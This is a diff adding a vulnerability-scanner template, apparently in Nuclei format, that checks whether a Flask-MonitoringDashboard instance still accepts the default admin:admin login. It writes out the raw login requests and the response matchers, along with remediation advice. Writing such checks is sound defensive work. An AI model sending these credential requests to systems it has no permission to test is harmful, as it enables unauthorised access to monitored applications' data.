@@ -1,0 +1,54 @@
+id: flask-monitoringdashboard-default-login
+name: Flask-MonitoringDashboard - Default Login
+author: franco944796
+severity: high
+description: Flask-MonitoringDashboard ships with the built-in credentials admin:admin, which stay active unless USERNAME and PASSWORD are set in the [authentication] section of its configuration. Logging in gives access to the monitored application's endpoints, request outliers with stack traces and request details, and the dashboard settings.
+tags:
+- flask
+- flask-monitoringdashboard
+- default-login
+- nuclei
+references:
+- https://github.com/flask-dashboard/Flask-MonitoringDashboard
+- https://flask-monitoringdashboard.readthedocs.io/en/latest/configuration.html
+info:
+  cwe-id: CWE-1393
+  remediation: 'Set USERNAME and PASSWORD in the [authentication] section of the Flask-MonitoringDashboard configuration, or restrict access to the /dashboard path.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  username: admin
+  password: admin
+requests:
+- raw:
+  - 'GET /dashboard/login HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /dashboard/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    name=admin&password=admin'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 302
+    - contains(location, "/dashboard/")
+    - 'contains(to_lower(header), "set-cookie: session=")'
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "ng-app=\"fmdApp\""))
